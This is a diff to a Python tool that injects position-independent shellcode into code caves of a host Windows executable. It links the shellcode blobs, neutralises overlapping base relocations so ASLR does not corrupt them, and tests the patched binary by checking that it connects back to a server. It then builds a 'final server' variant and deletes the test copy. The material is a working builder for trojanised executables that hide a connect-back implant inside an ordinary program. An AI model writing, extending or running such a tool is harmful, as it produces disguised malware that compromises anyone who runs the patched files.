@@ -6,6 +6,7 @@ from math import inf
 
 # from pickle import TRUE
 import subprocess
+import sys
 from tkinter import messagebox
 from typing import Dict, Tuple, List, Any
 import pefile
@@ -46,8 +47,28 @@ class Config:
     OUTPUT_PE = TARGET_PE + 输出后缀
     CAVES_JSON_SUFFIX = ".json"
     USED_CAVES_JSON = BasePath + "used_caves.json"
-    ip: str = "127.0.0.1"
-    port: int = 7878
+
+    _PROJECT_ROOT = os.path.dirname(_SCRIPT_DIR)
+    FINAL_SHELLCODE_DIR = os.path.join(_PROJECT_ROOT, "上海冲锋_最终服务器")
+    _BATCH_CONFIG_PATH = os.path.join(_SCRIPT_DIR, "batch_config.json")
+    try:
+        with open(_BATCH_CONFIG_PATH, "r", encoding="utf-8") as f:
+            _batch_config = json.load(f)
+        if not isinstance(_batch_config, list) or not _batch_config:
+            raise ValueError("batch_config.json 必须是非空数组")
+        _output_name = str(_batch_config[0]["output_name"]).strip()
+        if not _output_name:
+            raise ValueError("batch_config.json 第一项 output_name 为空")
+        if not _output_name.lower().endswith(".exe"):
+            _output_name += ".exe"
+    except (OSError, ValueError, KeyError, TypeError) as e:
+        print(f"[!] batch_config.json 加载失败: {e}")
+        exit(1)
+
+    FINAL_OUTPUT_PE = os.path.join(BasePath, _output_name)
+    # 服务器 IP/端口已改为 payload 编译期常量：
+    # 本地测试使用 上海冲锋\Common.h 的 127.0.0.1:7878；
+    # 最终产物使用 上海冲锋_最终服务器\ 的最终服务器 shellcode。
     # 用于存储 find_suitable_code_caves 返回的 RVA 地址
     Current_found_rvas = {}  # 实例化为字典，用于存储实际找到的RVA地址
     # =========================================================================
@@ -84,6 +105,37 @@ class Config:
         #     "rva": 0,
         # },
     ]
+
+    FINAL_SHELLCODES = [
+        {
+            "id": "main",
+            "name": "ShellCodeOEP",
+            "bin_file": os.path.join(FINAL_SHELLCODE_DIR, "ShellCodeOEP.bin"),
+            "json_file": os.path.join(FINAL_SHELLCODE_DIR, "ShellCodeOEP.json"),
+            "rva": 0,
+        },
+        {
+            "id": "InitEnv",
+            "name": "InitEnv",
+            "bin_file": os.path.join(FINAL_SHELLCODE_DIR, "InitEnv.bin"),
+            "json_file": os.path.join(FINAL_SHELLCODE_DIR, "InitEnv.json"),
+            "rva": 0,
+        },
+        {
+            "id": "FindHash",
+            "name": "FindHash",
+            "bin_file": os.path.join(FINAL_SHELLCODE_DIR, "FindHash.bin"),
+            "json_file": os.path.join(FINAL_SHELLCODE_DIR, "FindHash.json"),
+            "rva": 0,
+        },
+    ]
+
+    # 选择 cave 时必须同时容纳本地测试 shellcode 和最终服务器 shellcode。
+    for _local_sc, _final_sc in zip(SHELLCODES, FINAL_SHELLCODES):
+        _required_size = os.path.getsize(_local_sc["bin_file"])
+        if os.path.isfile(_final_sc["bin_file"]):
+            _required_size = max(_required_size, os.path.getsize(_final_sc["bin_file"]))
+        _local_sc["required_size"] = _required_size
     # =========================================================================
 
 
@@ -105,9 +157,9 @@ def find_suitable_code_cavesold(
     )
 
     try:
-        # 1. 获取所有shellcode的实际大小
+        # 1. 获取所有shellcode的实际大小（取本地测试与最终版本中的较大值）
         for sc in shellcode_configs:
-            sc["size"] = os.path.getsize(sc["bin_file"])
+            sc["size"] = int(sc.get("required_size", os.path.getsize(sc["bin_file"])))
             print(f"    - '{sc['name']}' 需要大小: {sc['size']} 字节。")
 
         # 2. 读取并解析可用的代码空间列表
@@ -179,7 +231,6 @@ def find_suitable_code_cavesold(
 
         if not sc_candidates:
             print(f"    - [!] 错误: 找不到适用于 '{sc['name']}' 的代码空间。")
-            ctypes.windll.user32.MessageBoxW(0, "文件空间耗尽", "操作完成", 0)
             return None
         candidate_lists.append(sc_candidates)
 
@@ -206,9 +257,6 @@ def find_suitable_code_cavesold(
             return found_rvas
 
     print("    - [!] 错误: 无法为所有shellcode找到一组互不冲突的注入位置。")
-    ctypes.windll.user32.MessageBoxW(
-        0, "错误", "无法为所有shellcode找到一组互不冲突的注入位置", 0
-    )
 
     return None
 
@@ -282,7 +330,6 @@ def find_suitable_code_caves(
     )
     if not main_candidates:
         print(f"    - [!] 错误: 找不到适用于 '{main_config['name']}' 的代码空间。")
-        ctypes.windll.user32.MessageBoxW(0, "文件空间耗尽", "操作完成", 0)
         return None
     print(
         f"[*] 已为 'main' 找到 {len(main_candidates)} 个候选空间，将从最低地址开始尝试。"
@@ -345,14 +392,7 @@ def find_suitable_code_caves(
 
                 return found_rvas  # 返回第一个找到的完整解
 
-        ctypes.windll.user32.MessageBoxW(
-            0, "错误", "未能为其他 shellcode 找到不冲突的组合", 0
-        )
         print("    - 未能为其他 shellcode 找到不冲突的组合。")
-
-    ctypes.windll.user32.MessageBoxW(
-        0, "错误", "严重错误: 遍历了所有 'main' 的可能性", 0
-    )
 
     print(
         "\n[!] 严重错误: 遍历了所有 'main' 的可能性，但仍无法找到一个能安置所有 shellcode 的方案。"
@@ -361,47 +401,35 @@ def find_suitable_code_caves(
 
 
 def process_and_patch_shellcode(
-    pe: pefile.PE, shellcode_config: dict
-) -> Tuple[bytes, dict, int]:
+    shellcode_config: dict,
+) -> Tuple[bytes, dict]:
     """
-    一个通用的函数，用于加载、重定位并返回处理后的Shellcode。
+    加载位置无关 shellcode。
+    新格式要求 relocations(DIR32 绝对地址重定位)为空；跨模块调用只通过
+    rel32_imports 在 PASS 2 按 RVA 差值回填，因此完全不依赖 ImageBase。
     """
     bin_file = shellcode_config["bin_file"]
     json_file = shellcode_config["json_file"]
-    base_rva = shellcode_config["rva"]
 
-    print(f"\n[*] Processing shellcode from '{bin_file}' at RVA 0x{base_rva:X}...")
+    print(f"\n[*] Processing shellcode from '{bin_file}'...")
 
     try:
         with open(bin_file, "rb") as f:
             shellcode_bytes = f.read()
-        with open(json_file, "r") as f:
+        with open(json_file, "r", encoding="utf-8") as f:
             shellcode_info = json.load(f)
     except FileNotFoundError as e:
         print(f"    - [!] Error: Cannot find file {e.filename}. Aborting.")
         raise
 
-    patched_shellcode = bytearray(shellcode_bytes)
-    if pe.OPTIONAL_HEADER is None:
-        raise RuntimeError("OPTIONAL_HEADER is None, cannot calculate runtime base VA")
-    runtime_base_va = pe.OPTIONAL_HEADER.ImageBase + base_rva
-    print(f"    - Shellcode runtime base VA for relocation is: 0x{runtime_base_va:X}")
+    if shellcode_info.get("relocations"):
+        raise RuntimeError(
+            "shellcode '%s' 仍包含 DIR32 绝对重定位 %s；请检查源码是否又引入全局变量/字符串常量"
+            % (shellcode_config["name"], shellcode_info["relocations"])
+        )
 
-    if "relocations" in shellcode_info and shellcode_info["relocations"]:
-        for reloc_offset in shellcode_info["relocations"]:
-            current_val_bytes = patched_shellcode[reloc_offset : reloc_offset + 4]
-            relative_offset = struct.unpack("<L", current_val_bytes)[0]
-            final_addr = runtime_base_va + relative_offset
-            patched_shellcode[reloc_offset : reloc_offset + 4] = struct.pack(
-                "<L", final_addr
-            )
-            print(
-                f"    - Relocated address at offset {reloc_offset}: relative 0x{relative_offset:X} -> final VA 0x{final_addr:X}"
-            )
-    else:
-        print("    - No self-relocations found in metadata.")
-
-    return bytes(patched_shellcode), shellcode_info, runtime_base_va
+    print("    - No DIR32 relocations (position independent).")
+    return bytes(shellcode_bytes), shellcode_info
 
 
 def inject_bytes_at_rva(pe: pefile.PE, rva: int, data: bytes):
@@ -417,6 +445,48 @@ def inject_bytes_at_rva(pe: pefile.PE, rva: int, data: bytes):
     except pefile.PEFormatError:
         print(f"[!] Error: Cannot map RVA 0x{rva:X} to a file offset.")
         raise
+
+
+def 清理覆盖区的基址重定位(pe: pefile.PE, overwritten_ranges):
+    """
+    覆盖宿主代码前，原 PE 的 .reloc 仍可能指向被覆盖字节。
+    开启 ASLR 时，Windows 加载器会按这些重定位项给对应 4 字节加上
+    实际基址与首选基址的差值，从而改坏已注入的 shellcode。
+
+    这里把与覆盖区间相交的重定位项类型改为 ABSOLUTE(0)，保留块结构。
+    修改 pefile 解析出的 RelocationData.type，确保 pe.write() 写回时
+    不会被原始结构数据覆盖。
+    overwritten_ranges: [(rva, length), ...]
+    """
+    if not overwritten_ranges:
+        return []
+
+    blocks = getattr(pe, "DIRECTORY_ENTRY_BASERELOC", None)
+    if not blocks:
+        return []
+
+    neutralized = []
+    for block in blocks:
+        for entry in getattr(block, "entries", []):
+            reloc_type = getattr(entry, "type", 0)
+            if not reloc_type:
+                continue
+
+            reloc_rva = entry.rva
+            # HIGHLOW=4字节，DIR64=8字节，其余旧类型按2字节处理。
+            field_size = {1: 2, 2: 2, 3: 4, 4: 2, 10: 8}.get(
+                reloc_type, 4
+            )
+            overlaps = any(
+                reloc_rva < start + length
+                and reloc_rva + field_size > start
+                for start, length in overwritten_ranges
+            )
+            if overlaps:
+                entry.type = 0
+                neutralized.append((reloc_rva, reloc_type))
+
+    return neutralized
 
 
 def 关闭重定位(pe: pefile.PE, 检测是否退出: bool):
@@ -465,7 +535,7 @@ def 处理pe() -> bool:
     try:
         print(f"[*] Loading target PE: {Config.TARGET_PE}")
         pe = pefile.PE(Config.TARGET_PE)
-        关闭重定位(pe, True)
+        # shellcode 全部使用 RVA/REL32 相对寻址，不再依赖 DYNAMIC_BASE 状态。
 
         all_shellcodes = Config.SHELLCODES
 
@@ -495,95 +565,76 @@ def 处理pe() -> bool:
 
         for sc_config in all_shellcodes:
             sc_id = sc_config["id"]
-            # 处理自身重定位
-            patched_bytes, info, runtime_base_va = process_and_patch_shellcode(
-                pe, sc_config
-            )
+            blob_rva = sc_config["rva"]
+            patched_bytes, info = process_and_patch_shellcode(sc_config)
 
             # 1. 将不可变的 bytes 转换为可变的 bytearray
             mutable_patched_bytes = bytearray(patched_bytes)
-
-            if sc_id == "main":
-                port_bytes = struct.pack(
-                    "<H", Config.port
-                )  # 使用 <H 表示2字节的端口号更标准
-                mutable_patched_bytes[
-                    info["exports"]["Port"] : info["exports"]["Port"] + 2
-                ] = port_bytes
-
-                ip_parts: List[int] = [int(part) for part in Config.ip.split(".")]
-
-                ip_bytes1 = struct.pack("<B", ip_parts[0])
-                ip_bytes2 = struct.pack("<B", ip_parts[1])
-                ip_bytes3 = struct.pack("<B", ip_parts[2])
-                ip_bytes4 = struct.pack("<B", ip_parts[3])
-
-                mutable_patched_bytes[
-                    info["exports"]["ip1"] : info["exports"]["ip1"] + 1
-                ] = ip_bytes1
-                mutable_patched_bytes[
-                    info["exports"]["ip2"] : info["exports"]["ip2"] + 1
-                ] = ip_bytes2
-                mutable_patched_bytes[
-                    info["exports"]["ip3"] : info["exports"]["ip3"] + 1
-                ] = ip_bytes3
-                mutable_patched_bytes[
-                    info["exports"]["ip4"] : info["exports"]["ip4"] + 1
-                ] = ip_bytes4
 
             # 存储处理后的数据
             processed_data[sc_id] = {
                 "bytes": mutable_patched_bytes,  # 使用 bytearray 以便后续修改
                 "info": info,
-                "base_va": runtime_base_va,
+                "rva": blob_rva,
             }
 
-            # 扫描并注册导出函数
+            # 扫描并注册导出函数（JSON 中的名称已规范化，例如 export_InitEnv）
             if "exports" in info:
                 for name, offset in info["exports"].items():
-                    if name.startswith("export_"):
-                        export_name = name[len("export_") :]
-                        export_va = runtime_base_va + offset
-                        if export_name in export_address_map:
-                            print(
-                                f"    - [!] Warning: Duplicate export '{export_name}' found! Overwriting previous entry."
-                            )
-                        export_address_map[export_name] = export_va
+                    export_name = name
+                    export_rva = blob_rva + offset
+                    if export_name in export_address_map:
                         print(
-                            f"[+] Registered export '{export_name}' from '{sc_config['name']}' at VA 0x{export_va:X}"
+                            f"    - [!] Warning: Duplicate export '{export_name}' found! Overwriting previous entry."
                         )
+                    export_address_map[export_name] = export_rva
+                    print(
+                        f"[+] Registered export '{export_name}' from '{sc_config['name']}' at RVA 0x{export_rva:X}"
+                    )
 
         print(f"\n[*] Export table constructed with {len(export_address_map)} entries.")
 
         # --- 步骤 3: 第二阶段 - 解析导入并链接 ---
-        print("\n" + "=" * 20 + " PASS 2: Resolving Imports and Linking " + "=" * 20)
+        print("\n" + "=" * 20 + " PASS 2: Resolving Rel32 Imports and Linking " + "=" * 20)
 
         for sc_id, data in processed_data.items():
             sc_name = next(sc["name"] for sc in all_shellcodes if sc["id"] == sc_id)
-            print(f"\n[*] Linking imports for '{sc_name}'...")
-            if "exports" in data["info"]:
-                found_imports = False
-                for name, offset in data["info"]["exports"].items():
-                    if name.startswith("import_"):
-                        found_imports = True
-                        import_name = name[len("import_") :]
+            print(f"\n[*] Linking rel32 imports for '{sc_name}'...")
+            rel32_imports = data["info"].get("rel32_imports", [])
+            if not rel32_imports:
+                print("    - No rel32 imports found to link.")
+                continue
 
-                        if import_name in export_address_map:
-                            target_va = export_address_map[import_name]
-                            # 将解析到的地址写入shellcode
-                            data["bytes"][offset : offset + 4] = struct.pack(
-                                "<L", target_va
-                            )
-                            print(
-                                f"    - Resolved import '{import_name}': Patched VA 0x{target_va:X} at offset {offset}."
-                            )
-                        else:
-                            print(
-                                f"    - [!] Critical Error: Unresolved import '{import_name}' for shellcode '{sc_name}'. Aborting."
-                            )
-                            raise KeyError(f"Unresolved import: {import_name}")
-                if not found_imports:
-                    print("    - No imports found to link.")
+            source_rva = data["rva"]
+            for item in rel32_imports:
+                symbol = item["symbol"]
+                offset = int(item["offset"])
+
+                if symbol not in export_address_map:
+                    print(
+                        f"    - [!] Critical Error: Unresolved rel32 import '{symbol}' for shellcode '{sc_name}'. Aborting."
+                    )
+                    raise KeyError(f"Unresolved rel32 import: {symbol}")
+
+                if offset < 0 or offset + 4 > len(data["bytes"]):
+                    raise ValueError(
+                        "invalid rel32 patch offset %d in '%s'" % (offset, sc_name)
+                    )
+
+                target_rva = export_address_map[symbol]
+                site_rva = source_rva + offset
+                # REL32 位移相对“下一条指令地址”（字段地址 + 4）计算；
+                # 两端都基于 RVA，加载时统一加上的 ImageBase 在差值中抵消。
+                disp = target_rva - (site_rva + 4)
+                if not (-0x80000000 <= disp <= 0x7FFFFFFF):
+                    raise ValueError(
+                        "rel32 displacement out of range: %d" % disp
+                    )
+
+                data["bytes"][offset : offset + 4] = struct.pack("<i", disp)
+                print(
+                    f"    - Resolved '{symbol}': site RVA 0x{site_rva:X} -> target RVA 0x{target_rva:X}, disp 0x{disp & 0xFFFFFFFF:08X}"
+                )
 
         # --- 步骤 4: 注入所有已链接的Shellcode ---
         print("\n" + "=" * 20 + " Final Pass: Injecting Patched Shellcodes " + "=" * 20)
@@ -591,6 +642,24 @@ def 处理pe() -> bool:
             sc_id = sc_config["id"]
             final_bytes = bytes(processed_data[sc_id]["bytes"])
             inject_bytes_at_rva(pe, sc_config["rva"], final_bytes)
+
+        # --- 步骤 4.5: 清理覆盖区间的基址重定位，避免 ASLR 加载时改坏 shellcode ---
+        overwritten_ranges = [
+            (sc_config["rva"], len(processed_data[sc_config["id"]]["bytes"]))
+            for sc_config in all_shellcodes
+        ]
+        neutralized_relocs = 清理覆盖区的基址重定位(pe, overwritten_ranges)
+        if neutralized_relocs:
+            print(
+                f"\n[*] Neutralized {len(neutralized_relocs)} base relocations "
+                "in overwritten ranges:"
+            )
+            for reloc_rva, reloc_type in neutralized_relocs:
+                print(
+                    f"    - RVA 0x{reloc_rva:X} type={reloc_type} -> ABSOLUTE"
+                )
+        else:
+            print("\n[*] No base relocations found in overwritten ranges.")
 
         # --- 步骤 5: 保存修改后的文件 ---
         print(f"\n[*] Writing final patched PE to: {Config.OUTPUT_PE}")
@@ -616,7 +685,7 @@ def 处理pe() -> bool:
     except KeyError as e:
         print(f"\n[!] An unexpected error occurred: {e}")
         print(
-            "    - Please check if your shellcode JSON files contain all required 'exports' and that all 'imports' have a matching 'export'."
+            "    - Please check if your shellcode JSON files contain all required 'exports' and that all 'rel32_imports' have a matching 'export'."
         )
         return False
     except Exception as e:
@@ -625,9 +694,135 @@ def 处理pe() -> bool:
     finally:
         if "pe" in locals() and pe:
             pe.close()
-            return True
 
-    return False
+    return True
+
+
+def 生成最终服务器产物(found_rvas: Dict[str, int]) -> str:
+    """用最终服务器 shellcode 在同一组 cave RVA 上生成最终产物。"""
+    print("\n" + "=" * 20 + " FINAL: Building final-server output " + "=" * 20)
+
+    if os.path.abspath(Config.FINAL_OUTPUT_PE).lower() == os.path.abspath(
+        Config.TARGET_PE
+    ).lower():
+        raise RuntimeError("最终输出路径与原始宿主相同")
+
+    with open(Config.TARGET_PE + Config.CAVES_JSON_SUFFIX, "r", encoding="utf-8") as f:
+        funcs = json.load(f)
+    cave_sizes = {
+        int(str(item["start_address"]), 16): int(item["size"]) for item in funcs
+    }
+
+    all_shellcodes = [dict(sc) for sc in Config.FINAL_SHELLCODES]
+    for sc_config in all_shellcodes:
+        sc_id = sc_config["id"]
+        if sc_id not in found_rvas:
+            raise RuntimeError(f"缺少 cave 记录: {sc_id}")
+        rva = int(found_rvas[sc_id])
+        sc_config["rva"] = rva
+        size = os.path.getsize(sc_config["bin_file"])
+        if rva not in cave_sizes or cave_sizes[rva] < size:
+            raise RuntimeError(
+                f"最终 shellcode '{sc_config['name']}' 需要 {size} 字节，"
+                f"RVA 0x{rva:X} 的空间为 {cave_sizes.get(rva, 0)}"
+            )
+
+    pe = pefile.PE(Config.TARGET_PE)
+    try:
+        processed_data = {}
+        export_address_map = {}
+
+        print(
+            "\n"
+            + "=" * 20
+            + " FINAL PASS 1: Processing Final Shellcodes and Collecting Exports "
+            + "=" * 20
+        )
+        for sc_config in all_shellcodes:
+            sc_id = sc_config["id"]
+            blob_rva = sc_config["rva"]
+            patched_bytes, info = process_and_patch_shellcode(sc_config)
+            processed_data[sc_id] = {
+                "bytes": bytearray(patched_bytes),
+                "info": info,
+                "rva": blob_rva,
+            }
+
+            if "exports" in info:
+                for name, offset in info["exports"].items():
+                    export_name = name
+                    export_rva = blob_rva + offset
+                    if export_name in export_address_map:
+                        print(
+                            f"    - [!] Warning: Duplicate final export '{export_name}'!"
+                        )
+                    export_address_map[export_name] = export_rva
+                    print(
+                        f"[+] Registered final export '{export_name}' at RVA 0x{export_rva:X}"
+                    )
+
+        print(f"\n[*] Final export table constructed with {len(export_address_map)} entries.")
+
+        print("\n" + "=" * 20 + " FINAL PASS 2: Resolving Rel32 Imports " + "=" * 20)
+        for sc_id, data in processed_data.items():
+            sc_name = next(sc["name"] for sc in all_shellcodes if sc["id"] == sc_id)
+            print(f"\n[*] Linking final rel32 imports for '{sc_name}'...")
+            rel32_imports = data["info"].get("rel32_imports", [])
+            if not rel32_imports:
+                print("    - No rel32 imports found to link.")
+                continue
+
+            source_rva = data["rva"]
+            for item in rel32_imports:
+                symbol = item["symbol"]
+                offset = int(item["offset"])
+                if symbol not in export_address_map:
+                    raise KeyError(
+                        f"Unresolved final rel32 import '{symbol}' for '{sc_name}'"
+                    )
+                if offset < 0 or offset + 4 > len(data["bytes"]):
+                    raise ValueError(
+                        "invalid final rel32 patch offset %d in '%s'" % (offset, sc_name)
+                    )
+
+                target_rva = export_address_map[symbol]
+                site_rva = source_rva + offset
+                disp = target_rva - (site_rva + 4)
+                if not (-0x80000000 <= disp <= 0x7FFFFFFF):
+                    raise ValueError("rel32 displacement out of range: %d" % disp)
+
+                data["bytes"][offset : offset + 4] = struct.pack("<i", disp)
+                print(
+                    f"    - Resolved final '{symbol}': site RVA 0x{site_rva:X} -> "
+                    f"target RVA 0x{target_rva:X}, disp 0x{disp & 0xFFFFFFFF:08X}"
+                )
+
+        print("\n" + "=" * 20 + " FINAL PASS 3: Injecting Final Shellcodes " + "=" * 20)
+        for sc_config in all_shellcodes:
+            sc_id = sc_config["id"]
+            final_bytes = bytes(processed_data[sc_id]["bytes"])
+            inject_bytes_at_rva(pe, sc_config["rva"], final_bytes)
+
+        overwritten_ranges = [
+            (sc_config["rva"], len(processed_data[sc_config["id"]]["bytes"]))
+            for sc_config in all_shellcodes
+        ]
+        neutralized_relocs = 清理覆盖区的基址重定位(pe, overwritten_ranges)
+        if neutralized_relocs:
+            print(
+                f"\n[*] Neutralized {len(neutralized_relocs)} base relocations "
+                "in final overwritten ranges."
+            )
+        else:
+            print("\n[*] No base relocations in final overwritten ranges.")
+
+        print(f"\n[*] Writing final-server PE to: {Config.FINAL_OUTPUT_PE}")
+        pe.write(Config.FINAL_OUTPUT_PE)
+    finally:
+        pe.close()
+
+    print(f"[SUCCESS] Final PE written: {Config.FINAL_OUTPUT_PE}")
+    return Config.FINAL_OUTPUT_PE
 
 
 # =========================================================================
@@ -646,7 +841,6 @@ def 检测是否成功() -> bool:
         response = requests.get(url, timeout=0.05)
         if response.status_code == 200:
             data = response.json()
-            print(f"server data:{data}")
             if (
                 data.get("server_running") is True
                 and data.get("connected_clients", 0) > 0
@@ -757,28 +951,44 @@ import time
 
 
 def main():
-    需要完成次数 = 1
+    missing_final = []
+    for sc_config in Config.FINAL_SHELLCODES:
+        for key in ("bin_file", "json_file"):
+            path = sc_config[key]
+            if not os.path.isfile(path):
+                missing_final.append(path)
+    if missing_final:
+        print("[!] 最终服务器 shellcode 文件缺失:")
+        for path in missing_final:
+            print(f"    - {path}")
+        return 1
+
     while True:
         检测并结束进程()
-        if 处理pe() == False:
-            messagebox.showinfo("无code空间", "成功")
-            exit()
-        # 启动进程()
+        if not 处理pe():
+            print("[!] 未能为当前宿主找到可用 cave 或写入测试产物，停止。")
+            return 1
+
         hProcess, hThread, pid, tid = 启动并暂停进程()
+        if not hThread:
+            print("[!] 启动测试进程失败。")
+            return 1
+
         恢复进程(hThread)
         timeout_seconds = 1
         start_time = time.time()
         success = False
         print(f"[*] Waiting for process to connect (timeout: {timeout_seconds}s)...")
-
+        # 新进程刚恢复时可能尚未出现在进程列表，先短暂等待再轮询；
+        # 优先检查服务端连接状态，避免进程存在性检查的竞态导致提前 break。
+        time.sleep(0.05)
         while time.time() - start_time < timeout_seconds:
-            if 进程是否存在() == False:
-                break
             if 检测是否成功():
                 print("\n[SUCCESS] Process connected successfully!")
                 success = True
                 break
-            # 短暂休眠避免CPU占用过高
+            if not 进程是否存在():
+                break
             time.sleep(0.01)
 
         检测并结束进程()
@@ -786,39 +996,46 @@ def main():
             print(
                 f"\n[!] Timeout: Process did not connect within {timeout_seconds} seconds."
             )
-        else:
-            canuse_json_file = Config.TARGET_PE + "_canuse.json"
+            continue
 
-            # 1. 尝试读取并加载现有的记录
-            try:
-                with open(canuse_json_file, "r") as f:
-                    # 文件存在，加载其内容到列表中
-                    all_successful_rvas = json.load(f)
-                    # 确保加载的是一个列表
-                    if not isinstance(all_successful_rvas, list):
-                        all_successful_rvas = []  # 如果格式不对，则重置为空列表
-            except (FileNotFoundError, json.JSONDecodeError):
-                # 文件不存在或为空/格式错误，初始化一个空列表
+        # 本地测试成功后，用最终服务器 shellcode 在同一组 cave 上重写最终产物。
+        try:
+            final_path = 生成最终服务器产物(Config.Current_found_rvas)
+        except Exception as e:
+            print(f"[!] 生成最终服务器产物失败: {e}")
+            return 1
+
+        # 只保留最终产物，删除中间测试产物。
+        try:
+            if os.path.exists(Config.OUTPUT_PE):
+                os.remove(Config.OUTPUT_PE)
+                print(f"[*] Removed intermediate test output: {Config.OUTPUT_PE}")
+            else:
+                print(f"[*] Intermediate test output already absent: {Config.OUTPUT_PE}")
+        except OSError as e:
+            print(f"[!] 删除中间测试产物失败: {e}")
+            return 1
+
+        canuse_json_file = Config.TARGET_PE + "_canuse.json"
+        try:
+            with open(canuse_json_file, "r", encoding="utf-8") as f:
+                all_successful_rvas = json.load(f)
+            if not isinstance(all_successful_rvas, list):
                 all_successful_rvas = []
+        except (FileNotFoundError, json.JSONDecodeError):
+            all_successful_rvas = []
 
-            print(f"{all_successful_rvas.__len__()}")
-            # 2. 检查当前成功的地址组合是否已存在于列表中
-            if Config.Current_found_rvas not in all_successful_rvas:
-                # 如果不存在，则追加
-                all_successful_rvas.append(Config.Current_found_rvas)
-                # 3. 将更新后的列表写回文件
-                with open(canuse_json_file, "w") as f:
-                    json.dump(all_successful_rvas, f, indent=4)
+        if Config.Current_found_rvas not in all_successful_rvas:
+            all_successful_rvas.append(Config.Current_found_rvas)
+            with open(canuse_json_file, "w", encoding="utf-8") as f:
+                json.dump(all_successful_rvas, f, indent=4)
 
-            print(
-                f"\n[SUCCESS] Successfully appended new RVA set to '{canuse_json_file}'."
-            )
-
-            # messagebox.showinfo("操作完成", "成功")
-            if all_successful_rvas.__len__() >= 需要完成次数:
-                # ctypes.windll.user32.MessageBoxW(0, "成功", "操作完成", 0)
-                break
+        print(
+            f"\n[SUCCESS] Successfully appended new RVA set to '{canuse_json_file}'."
+        )
+        print(f"[FINAL_OUTPUT] {final_path}", flush=True)
+        return 0
 
 
 if __name__ == "__main__":
-    main()
+    sys.exit(main())
